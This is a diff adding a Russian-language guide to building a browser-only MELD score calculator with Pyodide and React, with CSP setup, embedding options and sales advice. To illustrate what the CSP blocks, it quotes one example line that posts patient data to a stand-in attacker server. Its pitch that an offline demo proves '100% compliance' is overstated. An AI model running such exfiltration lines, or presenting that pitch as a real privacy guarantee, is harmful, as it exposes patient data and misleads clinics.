@@ -1,0 +1,242 @@
+Это подробный технический и продуктовый гайд для создания MVP (Minimum Viable Product) **"Privacy-First Medical Calculator"**.
+
+Ваша цель: создать веб-компонент, который клиника может вставить к себе на сайт, и который считает медицинские показатели (риски, дозировки) строго внутри браузера, без отправки данных на сервер.
+
+***
+
+## 🏗️ Технический Стек (Keep It Simple)
+
+Для MVP не усложняйте. Нам нужно доказать концепцию безопасности и работы Wasm.
+
+1.  **Язык логики:** Python (понятен врачам и исследователям).
+2.  **Wasm Runtime:** **Pyodide** (самый зрелый порт CPython в WebAssembly).
+3.  **Frontend:** **React** + **Vite** (быстрая сборка) + **Tailwind CSS** (красивый UI "из коробки").
+4.  **Delivery:** Статический HTML/JS бандл или Iframe.
+
+***
+
+## 🚀 Шаг 1: Подготовка "Мозгов" (Python-скрипт)
+
+Для MVP возьмем реальный, востребованный медицинский алгоритм. Например, **MELD Score** (Model for End-Stage Liver Disease) — используется для оценки тяжести заболеваний печени. Он чуть сложнее BMI, поэтому выглядит "серьезно".
+
+Создайте файл `model.py`:
+
+```python
+import math
+
+def calculate_meld(bilirubin, inr, creatinine):
+    """
+    Рассчитывает MELD Score.
+    Формула: 3.78 * ln(bilirubin) + 11.2 * ln(INR) + 9.57 * ln(creatinine) + 6.43
+    """
+    # Валидация входных данных (медицинская логика)
+    if bilirubin < 1: bilirubin = 1
+    if inr < 1: inr = 1
+    if creatinine < 1: creatinine = 1
+    if creatinine > 4: creatinine = 4
+    
+    score = (3.78 * math.log(bilirubin)) + (11.2 * math.log(inr)) + (9.57 * math.log(creatinine)) + 6.43
+    
+    # Округление до целого по правилам MELD
+    return round(score)
+
+def get_risk_level(score):
+    if score >= 40: return "71.3% смертность за 3 месяца"
+    if score >= 30: return "52.6% смертность за 3 месяца"
+    if score >= 20: return "19.6% смертность за 3 месяца"
+    if score >= 10: return "6.0% смертность за 3 месяца"
+    return "1.9% смертность за 3 месяца"
+```
+
+***
+
+## ⚙️ Шаг 2: Интеграция Pyodide (React + Wasm)
+
+Создаем React приложение. Нам нужно загрузить Pyodide, передать в него наш Python-код и вызывать функцию из JS.
+
+**Установка:**
+`npm create vite@latest my-med-calc -- --template react`
+
+**Код компонента (`Calculator.jsx`):**
+
+```jsx
+import React, { useState, useEffect, useRef } from 'react';
+
+// Python-код как строка (в MVP проще так, чем грузить файл)
+const pythonCode = `
+import math
+def calculate_meld(bilirubin, inr, creatinine):
+    if bilirubin < 1: bilirubin = 1
+    if inr < 1: inr = 1
+    if creatinine < 1: creatinine = 1
+    if creatinine > 4: creatinine = 4
+    score = (3.78 * math.log(bilirubin)) + (11.2 * math.log(inr)) + (9.57 * math.log(creatinine)) + 6.43
+    return round(score)
+`;
+
+export default function Calculator() {
+  const [pyodide, setPyodide] = useState(null);
+  const [result, setResult] = useState(null);
+  const [loading, setLoading] = useState(true);
+  
+  // Inputs
+  const [bilirubin, setBilirubin] = useState('');
+  const [inr, setInr] = useState('');
+  const [creatinine, setCreatinine] = useState('');
+
+  useEffect(() => {
+    const loadPyodide = async () => {
+      // Загружаем скрипт Pyodide с CDN (для MVP)
+      // В продакшене лучше захостить файлы локально
+      const script = document.createElement('script');
+      script.src = "https://cdn.jsdelivr.net/pyodide/v0.25.0/full/pyodide.js";
+      script.onload = async () => {
+        const pyInstance = await window.loadPyodide();
+        // Загружаем наш Python код в виртуальную машину
+        await pyInstance.runPythonAsync(pythonCode);
+        setPyodide(pyInstance);
+        setLoading(false);
+      };
+      document.body.appendChild(script);
+    };
+    loadPyodide();
+  }, []);
+
+  const handleCalculate = async () => {
+    if (!pyodide) return;
+    try {
+      // Вызываем Python функцию из JS
+      const code = `calculate_meld(${parseFloat(bilirubin)}, ${parseFloat(inr)}, ${parseFloat(creatinine)})`;
+      const score = await pyodide.runPythonAsync(code);
+      setResult(score);
+    } catch (e) {
+      console.error("Calculation error", e);
+      alert("Ошибка в данных");
+    }
+  };
+
+  if (loading) return <div className="p-10">Загрузка движка безопасности...</div>;
+
+  return (
+    <div className="max-w-md mx-auto bg-white p-6 rounded-xl shadow-lg border border-gray-200">
+      <h2 className="text-xl font-bold mb-4 text-blue-900">MELD Score Калькулятор</h2>
+      <p className="text-xs text-gray-500 mb-4">🔒 Данные обрабатываются локально в вашем браузере</p>
+      
+      <div className="space-y-3">
+        <input 
+          type="number" 
+          placeholder="Bilirubin (mg/dL)" 
+          className="w-full p-2 border rounded"
+          onChange={(e) => setBilirubin(e.target.value)}
+        />
+        <input 
+          type="number" 
+          placeholder="INR" 
+          className="w-full p-2 border rounded"
+          onChange={(e) => setInr(e.target.value)}
+        />
+        <input 
+          type="number" 
+          placeholder="Creatinine (mg/dL)" 
+          className="w-full p-2 border rounded"
+          onChange={(e) => setCreatinine(e.target.value)}
+        />
+        
+        <button 
+          onClick={handleCalculate}
+          className="w-full bg-blue-600 text-white py-2 rounded hover:bg-blue-700 font-semibold"
+        >
+          Рассчитать риск
+        </button>
+      </div>
+
+      {result !== null && (
+        <div className="mt-6 p-4 bg-blue-50 rounded-lg text-center">
+          <div className="text-sm text-blue-800">Результат (Score):</div>
+          <div className="text-3xl font-bold text-blue-900">{result}</div>
+        </div>
+      )}
+    </div>
+  );
+}
+```
+
+***
+
+## 🛡️ Шаг 3: Реализация "Privacy-First" (Киллер-фича)
+
+Чтобы продать это юристам и директорам по безопасности, нужно не просто сказать "это безопасно", а **технически запретить** отправку данных.
+
+Добавьте этот мета-тег в `index.html` в секцию `<head>`. Это **Content Security Policy (CSP)**.
+
+```html
+<meta 
+  http-equiv="Content-Security-Policy" 
+  content="
+    default-src 'self'; 
+    script-src 'self' 'unsafe-eval' https://cdn.jsdelivr.net; 
+    style-src 'self' 'unsafe-inline'; 
+    connect-src https://cdn.jsdelivr.net; 
+    img-src 'self' data:;
+  "
+>
+```
+**Что это делает:**
+1.  Браузер запрещает этому сайту отправлять данные (`connect-src`) куда-либо, кроме CDN (откуда мы качаем Pyodide).
+2.  Если злоумышленник (или ошибка в коде) попытается отправить `fetch('https://my-hacker-server.com', { data: patientData })`, браузер заблокирует запрос с красной ошибкой в консоли.
+3.  **Аргумент для продажи:** "Мы ставим на калькулятор 'цифровой намордник'. Даже если мы захотим украсть данные, браузер нам не даст".
+
+***
+
+## 📦 Шаг 4: Упаковка для клиента
+
+Клиенту (клинике) нужен простой способ вставить это на сайт.
+
+**Вариант А (Простой): Iframe**
+Вы хостите приложение на своем домене (например, `calc.medical-wasm.com/liver-score`).
+Клиент вставляет:
+```html
+<iframe 
+  src="https://calc.medical-wasm.com/liver-score" 
+  width="100%" 
+  height="500" 
+  style="border:none;"
+  sandbox="allow-scripts allow-same-origin" 
+></iframe>
+```
+*Важно:* Атрибут `sandbox` без флага `allow-top-navigation` или `allow-popups` дополнительно гарантирует изоляцию.
+
+**Вариант Б (Enterprise): JS-Widget**
+Вы собираете проект в один JS-файл (через Vite build configuration) и даете клиенту:
+```html
+<div id="med-calc-root"></div>
+<script src="https://cdn.yourservice.com/widget.js"></script>
+```
+
+***
+
+## 💰 Шаг 5: Питч и Продажа (Go-to-Market)
+
+**Кому писать:**
+1.  Директорам по маркетингу частных клиник.
+2.  Руководителям IT-департаментов лабораторий.
+3.  Главврачам небольших узкопрофильных клиник (кардиология, гепатология).
+
+**Что показать (Демо):**
+1.  Откройте ноутбук на встрече (или Zoom).
+2.  Загрузите страницу с калькулятором.
+3.  **Выключите Wi-Fi.**
+4.  Введи данные и нажми "Рассчитать".
+5.  Скажите: *"Видите? Расчет произошел мгновенно. Интернета нет. Значит, данные пациента физически не могли уйти на сервер. Это 100% Compliance c законом о персональных данных".*
+
+**Ценообразование (MVP):**
+*   **Бесплатно:** Дайте им BMI калькулятор (самый простой), чтобы поставить логотип "Powered by YourName" и наработать портфолио.
+*   **платно ($500/год):** Сложный калькулятор (MELD, Кардиориск) с их брендингом и цветами.
+*   **Enterprise ($5000/год):** Конструктор, где они сами могут загружать Python-скрипты своих врачей.
+
+### Чек-лист для старта сегодня:
+1.  [ ] Установи Node.js и Python.
+2.  [ ] Сделай `npm create vite` и скопируй код выше.
+3.  [ ] Запусти локально, поиграйся с Pyodide.
+4.  [ ] Залей на Vercel/Netlify (бесплатно).
+5.  [ ] Скинь ссылку знакомому врачу или dev-другу с вопросом: "Выглядит надежно?".
